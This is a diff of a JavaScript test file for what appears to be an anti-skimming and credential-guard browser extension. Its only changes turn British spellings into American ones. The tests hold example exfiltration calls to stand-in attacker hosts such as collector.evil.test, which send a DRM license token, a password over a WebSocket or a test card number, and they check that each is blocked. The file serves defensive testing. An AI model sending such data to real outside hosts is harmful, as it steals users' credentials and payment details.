@@ -297,7 +297,7 @@ function makeHarness(options) {
   photo.setAttribute('src', 'https://images.cdn.test/thumb.jpg');
   assert.strictEqual(frame.state.srcs.length, before + 4, 'signed image links, same-site images and other attributes stay native');
   console.log('  ok  - pixels and script addresses carrying a card or password are refused; ordinary images load');
-  /* The top-page skimmer guard (src/content.js) closes the same gap; its behaviour is checked in a real browser
+  /* The top-page skimmer guard (src/content.js) closes the same gap; its behavior is checked in a real browser
      (behavioral2 skimmer case: 0 sink hits), and the shipped build must carry the hooks. */
   const pageGuard = fs.readFileSync(path.join(ROOT, 'content.min.js'), 'utf8');
   assert(/guardSkimSrc\(HTMLImageElement\.prototype,"src","an image"\)/.test(pageGuard)
@@ -365,24 +365,24 @@ function makeHarness(options) {
     /credential guard/,
     'trusting Spotify\'s Fastly host does not trust every Fastly tenant');
 
-  /* An embedded Vimeo player without Widevine licenses through PlayReady; refusing its licence token showed
+  /* An embedded Vimeo player without Widevine licenses through PlayReady; refusing its license token showed
      "Rights issue" instead of the video. */
   const vimeoEmbed = makeHarness({
     href: 'https://player.vimeo.com/video/76979871',
     ancestorOrigins: ['https://iri-dev.github.io'],
   });
-  const licenceToken = 'ExpressPlayToken=' + 'AQAAABJjYXBpLmV4cHJlc3NwbGF5LmNvbQ'.repeat(3);
-  await vimeoEmbed.sandbox.fetch('https://pr.service.expressplay.com/playready/RightsManager.asmx?' + licenceToken);
-  assert.strictEqual(vimeoEmbed.state.fetches.length, 1, 'an embedded player may fetch its DRM licence');
-  assert.strictEqual(vimeoEmbed.state.emits.length, 0, 'and the licence request is not reported as token exfiltration');
+  const licenseToken = 'ExpressPlayToken=' + 'AQAAABJjYXBpLmV4cHJlc3NwbGF5LmNvbQ'.repeat(3);
+  await vimeoEmbed.sandbox.fetch('https://pr.service.expressplay.com/playready/RightsManager.asmx?' + licenseToken);
+  assert.strictEqual(vimeoEmbed.state.fetches.length, 1, 'an embedded player may fetch its DRM license');
+  assert.strictEqual(vimeoEmbed.state.emits.length, 0, 'and the license request is not reported as token exfiltration');
   await assert.rejects(
-    vimeoEmbed.sandbox.fetch('https://collector.evil.test/rights?' + licenceToken),
+    vimeoEmbed.sandbox.fetch('https://collector.evil.test/rights?' + licenseToken),
     /credential guard/,
-    'the same licence token sent anywhere else is still refused');
+    'the same license token sent anywhere else is still refused');
   await assert.rejects(
-    vimeoEmbed.sandbox.fetch('https://expressplay.com.evil.test/rights?' + licenceToken),
+    vimeoEmbed.sandbox.fetch('https://expressplay.com.evil.test/rights?' + licenseToken),
     /credential guard/,
-    'a lookalike of the licence service gains no trust');
+    'a lookalike of the license service gains no trust');
 
   const ws = new frame.sandbox.WebSocket('wss://collector.evil.test/socket');
   ws.send('password=correct horse battery staple');
@@ -393,13 +393,13 @@ function makeHarness(options) {
   assert.strictEqual(frame.state.formSubmits.length, 0, 'programmatic form.submit cannot bypass the guard');
   const submitEvent = frame.fire('submit', form);
   assert.strictEqual(submitEvent.defaultPrevented && submitEvent.immediateStopped, true,
-    'native submit events are cancelled before page listeners can send the form');
+    'native submit events are canceled before page listeners can send the form');
 
   frame.config.blockTokenExfil = false;
   frame.config.detectSkimmers = false;
   frame.config.paymentCardGuard = false;
   await frame.sandbox.fetch('https://collector.evil.test/disabled', { body: 'card=4111111111111111' });
-  assert.strictEqual(frame.state.fetches.length, 3, 'all three user toggles are honoured in child frames');
+  assert.strictEqual(frame.state.fetches.length, 3, 'all three user toggles are honored in child frames');
 
   /* A child frame is refused whatever page it sits in -- including a first-party
      frame of a site the reader trusts. There is no first-party exemption, because
